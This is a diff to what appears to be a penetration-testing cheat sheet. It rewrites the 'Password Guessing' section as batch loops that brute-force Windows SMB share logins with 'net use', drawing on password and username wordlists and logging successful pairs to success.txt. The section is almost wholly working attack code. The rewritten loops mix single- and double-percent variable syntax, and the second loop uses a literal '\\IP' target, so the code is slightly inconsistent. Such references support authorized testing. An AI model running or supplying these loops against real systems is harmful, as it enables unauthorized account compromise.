@@ -96,7 +96,24 @@ done
 ## Password Guessing
 
 ```
-for /f %i in (password.lst) do @echo %i & net use \\[ip] %i /u:[user] 2>nul && pause
-for /f %i in (user.txt) do @(for /f %j in (pass.txt) do @echo %i:%j & @net use \\IP %j /u:%i 2>nul && echo %i:%j >> success.txt && net use \\ip /del)
+set IP=192.168.1.50
+set SHARE=share
+set USER=myuser
+for /f %i in (password.lst) do (
+    echo %i
+    net use \\%IP%\%SHARE% %i /user:%USER% 2>nul && pause
+)
+
+for /f %%i in (user.txt) do (
+    for /f %%j in (pass.txt) do (
+        echo %%i:%%j
+        net use \\IP %%j /u:%%i 2>nul
+        if not errorlevel 1 (
+            echo %%i:%%j >> success.txt
+            net use \\IP /del
+        )
+    )
+)
+
 ```
 
